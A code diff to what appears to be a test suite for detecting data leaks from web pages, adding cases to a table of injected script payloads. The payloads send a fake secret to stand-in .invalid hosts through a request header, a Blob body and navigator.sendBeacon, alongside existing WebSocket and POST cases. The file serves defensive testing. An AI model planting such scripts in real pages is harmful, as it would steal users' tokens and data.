@@ -97,6 +97,13 @@ const REQUESTED_SECRETS = {
   'in the address of a socket': `<script>new WebSocket('ws://socket.invalid/?t=' + ['FAKE', 'SECRET', 'not', 'a', 'password'].join('-'))</script>`,
   'in the body of a request':
     "<script>fetch('http://post.invalid/', { method: 'POST', body: ['FAKE-SECRET', 'not-a-password'].join('-') })</script>",
+  'in a header of a request':
+    "<script>fetch('http://head.invalid/', { headers: { 'x-token': ['FAKE-SECRET', 'not-a-password'].join('-') } })</script>",
+  // The event of such a request names no body.
+  'in a body sent as a blob':
+    "<script>fetch('http://blob.invalid/', { method: 'POST', body: new Blob(['FAKE-SECRET', '-not-a-password']) })</script>",
+  'in a body sent by a beacon':
+    "<script>navigator.sendBeacon('http://beacon.invalid/', new Blob(['FAKE-SECRET', '-not-a-password']))</script>",
 }
 
 for (const [place, html] of Object.entries(REQUESTED_SECRETS)) {
